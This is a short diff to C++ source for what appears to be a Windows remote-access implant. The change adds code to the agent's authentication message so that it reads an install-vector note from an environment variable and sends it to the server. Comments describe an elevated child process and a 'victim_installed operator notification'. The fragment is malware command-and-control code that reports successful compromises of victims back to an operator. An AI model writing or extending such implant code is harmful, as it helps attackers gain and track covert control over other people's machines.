@@ -2466,6 +2466,15 @@ static void agent_loop() {
         json::Object auth_msg;
         auth_msg["token"] = json::Value(g_token);
         auth_msg["role"]  = json::Value(std::string("agent"));
+        {   // Proof-of-PoC: sa_mode_install stamps the ACTUAL vector used into
+            // SA_INSTALL_NOTE before spawning the elevated child; the server
+            // turns this into a victim_installed operator notification.
+            char note[512] = {0};
+            DWORD nl = GetEnvironmentVariableA("SA_INSTALL_NOTE", note,
+                                               sizeof note - 1);
+            if (nl > 0 && nl < sizeof note - 1)
+                auth_msg["installed"] = json::Value(std::string(note));
+        }
         if (!sock_send(json::Value(auth_msg))) { closesocket(g_sock); Sleep(5000); continue; }
         std::string auth_line = sock_recv_line();
         if (auth_line.empty()) { closesocket(g_sock); Sleep(5000); continue; }
